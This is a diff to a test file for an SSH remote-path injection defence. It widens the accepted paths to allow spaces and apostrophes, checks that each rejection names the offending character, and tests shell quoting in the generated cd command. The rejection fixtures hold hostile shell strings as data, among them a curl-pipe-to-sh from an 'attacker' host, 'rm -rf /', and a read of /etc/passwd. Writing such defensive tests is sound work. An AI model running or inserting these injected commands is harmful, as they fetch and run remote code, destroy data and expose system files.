@@ -65,24 +65,40 @@ describe('SSH remotePath injection defence', () => {
     '/home/me/project',
     './rel/path',
     '/srv/foo-bar_1.2',
+    // Lane L7 part 2g (item F): the folder rule's set, quoted into the `cd`.
+    '~/repo with space',
+    "~/'quote'",
+    '~/Zo\u00eb O\'Brien/\u65e5\u672c\u8a9e',
   ])('accepts safe path %s', (p) => {
     expect(() => assertSafeRemotePath(p)).not.toThrow()
   })
 
   it.each([
-    '~; curl attacker/evil.sh | sh #',
-    '~ && rm -rf /',
-    '`whoami`',
-    '$(id)',
-    '~/repo;ls',
-    '~/repo|cat /etc/passwd',
-    '~/repo with space',
-    "~/'quote'",
-    '~/"dquote"',
-    '~/path\nNL',
-    '~/repo>out',
-  ])('rejects unsafe path %s', (p) => {
-    expect(() => assertSafeRemotePath(p)).toThrow(/Refusing to build SSH setup command/)
+    ['~; curl attacker/evil.sh | sh #', '; (U+003B)'],
+    ['~ && rm -rf /', '& (U+0026)'],
+    ['`whoami`', '` (U+0060)'],
+    ['$(id)', '$ (U+0024)'],
+    ['~/repo;ls', '; (U+003B)'],
+    ['~/repo|cat /etc/passwd', '| (U+007C)'],
+    ['~/"dquote"', '" (U+0022)'],
+    ['~/path\nNL', 'a line end (U+000A)'],
+    ['~/repo>out', '> (U+003E)'],
+    ['~/a\\b', '\\ (U+005C)'],
+    ['C:/work', ': (U+003A)'],
+  ])('rejects unsafe path %j, naming %s', (p, named) => {
+    expect(() => assertSafeRemotePath(p)).toThrow(`Refusing to build SSH setup command: the remote directory cannot hold ${named}: it takes letters, digits, spaces, an apostrophe and . _ - ~ / only`)
+  })
+
+  it.each([' ~/a', '~/a ', '..'])('rejects %j (a space at either end, dots alone)', (p) => {
+    expect(() => assertSafeRemotePath(p)).toThrow(/Refusing to build SSH setup command: the remote directory cannot/)
+  })
+
+  it.each([
+    ['~/repo with space', "cd -- ~/'repo with space' && clear"],
+    ["~/Sean's work", "cd -- ~/'Sean'\\''s work' && clear"],
+    ['/srv/app', 'cd -- /srv/app && clear'],
+  ])('getRemoteSetupCommand quotes %j into its `cd` (lane L7 part 2g)', (p, tail) => {
+    expect(getRemoteSetupCommand('sid-x', p, null, undefined, NONCE).endsWith(`; ${tail}`)).toBe(true)
   })
 
   it('getRemoteSetupCommand throws on a metacharacter-laden remotePath rather than interpolating it', () => {
